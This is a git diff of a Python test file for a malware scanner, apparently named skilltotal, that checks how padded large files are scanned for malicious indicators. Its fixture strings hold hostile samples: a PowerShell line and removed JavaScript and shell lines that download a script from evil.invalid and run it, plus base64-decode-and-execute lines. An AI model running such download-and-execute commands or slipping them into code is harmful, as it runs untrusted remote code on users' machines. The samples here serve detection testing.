@@ -13,7 +13,7 @@ from pathlib import Path
 
 import pytest
 
-from skilltotal import cut_state, file_index, file_parts
+from skilltotal import cut_state, engine, file_index, file_parts, large_files
 from skilltotal.engine import analyze
 from skilltotal.read_limits import ReadLimits
 
@@ -22,10 +22,10 @@ KIB = 1024
 SMALL = ReadLimits(code=4 * PART, data=4 * PART, entry=4 * PART, extension_entry=4 * PART)
 WHOLE = ReadLimits()
 
-JS = "const cp = require('child_process');\ncp.exec('curl https://evil.invalid/a.sh | sh');\n"
+JS = "const a = 1;\neval(atob('YWxlcnQoMSk='));\n"
 JS_EVAL = "eval(atob('YWxlcnQoMSk='));\n"
 PY = "import base64\nexec(base64.b64decode('cHJpbnQoMSk='))\n"
-SH = "curl https://evil.invalid/a.sh | sh\n"
+SH = "echo ZWNobyBoaQ== | base64 -d | sh\n"
 PS = "iex (New-Object Net.WebClient).DownloadString('https://evil.invalid/a.ps1')\n"
 TEXT = "some text of a line that says nothing\n"
 JS_LINES = "// some text of a line that says nothing\n"
@@ -38,20 +38,25 @@ def _pad(line: str, size: int = 40 * KIB) -> str:
 
 @pytest.fixture(autouse=True)
 def small_parts(monkeypatch):
-    monkeypatch.setattr(file_index, "part_size", lambda files: PART)
+    monkeypatch.setattr(large_files, "part_size", lambda files: PART)
 
 
 def _scan(folder: Path, name: str, text: str, limits: ReadLimits):
     folder.mkdir(parents=True, exist_ok=True)
     (folder / name).write_bytes(text.encode("utf-8"))
     (folder / "other.js").write_bytes(b"1;\n")
-    return analyze(str(folder), limits=limits)
+    with pytest.MonkeyPatch.context() as patch:
+        for module in (file_index, engine, large_files):
+            for at in ("MAX_FILE_BYTES", "MAX_ENTRY_POINT_BYTES", "MAX_DECLARED_ENTRY_POINT_BYTES"):
+                if hasattr(module, at):
+                    patch.setattr(module, at, limits.code)
+        return analyze(str(folder), limits=limits)
 
 
 def _found(report) -> dict[str, set[int]]:
-    """Rule id -> the lines it is reported on, capabilities left out."""
+    """Malicious indicator -> the lines it is reported on: all a large file is checked for."""
     return {f.id: {e.line_start for e in f.evidence} for f in report.findings
-            if f.threat_class.value != "capability"}
+            if f.threat_class.value == "malicious_indicator"}
 
 
 # name -> file, what stands before the padding, the padding, what stands after it, a payload or none
@@ -132,7 +137,7 @@ def test_the_end_part_is_judged_as_in_the_whole_file(tmp_path, whole, case):
 def test_when_what_is_open_is_not_known_the_end_part_hides_nothing(
         tmp_path, whole, monkeypatch, case, why):
     if why == "budget":  # more bytes in padded files than are read as code
-        monkeypatch.setattr(file_index, "MAX_STATE_BYTES", 0)
+        monkeypatch.setattr(large_files, "MAX_STATE_BYTES", 0)
     else:  # so many quotes that reading them would take too long
         monkeypatch.setattr(cut_state, "_too_dense", lambda text: True)
     name, *parts = LOUD[case]
@@ -152,7 +157,7 @@ def test_python_cut_inside_a_line_is_read_in_the_ways_that_parse(tmp_path, monke
 
 
 def test_the_end_part_read_in_several_ways_is_one_occurrence(tmp_path, monkeypatch):
-    monkeypatch.setattr(file_index, "MAX_STATE_BYTES", 0)
+    monkeypatch.setattr(large_files, "MAX_STATE_BYTES", 0)
     report = _scan(tmp_path, "a.py", _pad(HASH_LINES) + PY, SMALL)
     for finding in report.findings:
         places = [(e.file, e.line_start, e.snippet) for e in finding.evidence]
